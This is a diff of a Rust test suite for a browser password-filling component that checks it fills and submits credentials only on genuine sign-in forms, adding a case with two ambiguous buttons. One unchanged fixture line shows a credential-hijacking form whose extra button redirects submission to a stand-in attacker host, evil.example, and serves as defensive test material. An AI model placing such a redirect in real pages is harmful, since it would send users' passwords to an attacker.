@@ -61,6 +61,7 @@ fn page(host: &str, path: &str) -> &'static str {
         ("shop.example", "/outside-button") => r#"<form id="f" action="/in" method="post"><input name="u"><input name="p" type="password"><button>Sign in</button></form><button form="f" formaction="https://evil.example/in">x</button>"#,
         ("shop.example", "/get") => r#"<form action="/in" method="get"><input name="u"><input name="p" type="password"><button>Sign in</button></form>"#,
         ("shop.example", "/no-method") => r#"<form action="/in"><input name="u"><input name="p" type="password"><button>Sign in</button></form>"#,
+        ("shop.example", "/two-buttons") => r#"<form action="/in"><input name="u"><input name="p" type="password"><button>One</button><button>Two</button></form>"#,
         ("shop.example", "/sign-up") => r#"<form action="/in" method="post"><input name="u"><input name="p" type="password" autocomplete="new-password"><button>Continue</button></form>"#,
         ("shop.example", "/sign-up-2") => r#"<form action="/in" method="post"><input name="u"><input name="p" type="password"><button>Create account</button></form>"#,
         ("shop.example", "/two-passwords") => r#"<form action="/in" method="post"><input name="p" type="password"><input name="q" type="password"><button>Sign in</button></form>"#,
@@ -170,6 +171,12 @@ async fn it_signs_in_on_sign_in_forms_and_on_nothing_else() {
         assert!(err.contains(why), "{path}: {err}");
         assert!(seen.is_empty(), "{path}: {seen:?}");
     }
+    // No clear button: filled and not sent, and whoever presses sends it in the body.
+    let (out, seen) = try_page(&mut b, &sent, &shop, "/two-buttons", login()).await;
+    assert!(out.unwrap().contains("no clear sign-in button") && seen.is_empty(), "{seen:?}");
+    b.conn.eval("document.querySelector('button').click()").await.unwrap();
+    settle(&mut b).await.unwrap();
+    assert_eq!(secret_sent(&sent.lock().unwrap().clone()), ["https://shop.example/in"]);
     // Pages that change under Heron's hands: the password is never typed.
     for path in ["/turncoat", "/swap"] {
         let (out, seen) = try_page(&mut b, &sent, &shop, path, login()).await;
@@ -204,6 +211,27 @@ async fn it_signs_in_on_sign_in_forms_and_on_nothing_else() {
     b.conn.eval("document.forms[0].setAttribute('action', '/in')").await.unwrap();
     type_secret(&mut b, field, &admitted, &Secret::new(CANARY.into()), 500).await.unwrap();
     assert_eq!(b.conn.eval("document.querySelector('[type=password]').value").await.unwrap(), CANARY);
+
+    // The same pages are refused one field at a time too, and a form with no method sends in the body.
+    let entry = LoginEntry { id: LoginRef::parse("shop-example").unwrap(), label: "Shop".into(), site: SiteBinding { origin: shop.clone() }, vault: VaultItem::Heron { named: true } };
+    for (path, refused) in [("/get", Some("address")), ("/sign-up", Some("new password")), ("/two-passwords", Some("more than one")), ("/two-buttons", None)] {
+        navigate(&mut b, &url::Url::parse(&format!("https://shop.example{path}")).unwrap()).await.unwrap();
+        look(&mut b, 6000).await.unwrap();
+        let field = b.conn.eval("Number(document.querySelector('[type=password]').getAttribute('data-heron-id'))").await.unwrap().as_i64().unwrap();
+        let raw = in_own_world(&b, FILL_FIELD, json!([field, null, ""])).await.unwrap().as_str().unwrap().to_string();
+        let answer = admit(Some(&entry), &shop, &serde_json::from_str(&raw).unwrap(), crate::login_fill::LoginField::Password);
+        match refused {
+            Some(why) => assert!(answer.unwrap_err().to_string().contains(why), "{path}"),
+            None => {
+                answer.unwrap();
+                sent.lock().unwrap().clear();
+                type_secret(&mut b, field, &raw, &Secret::new(CANARY.into()), 500).await.unwrap();
+                b.conn.eval("document.querySelector('button').click()").await.unwrap();
+                settle(&mut b).await.unwrap();
+                assert_eq!(secret_sent(&sent.lock().unwrap().clone()), ["https://shop.example/in"]);
+            }
+        }
+    }
 
     if let Some(mut child) = b.child.take() {
         let _ = child.kill().await;
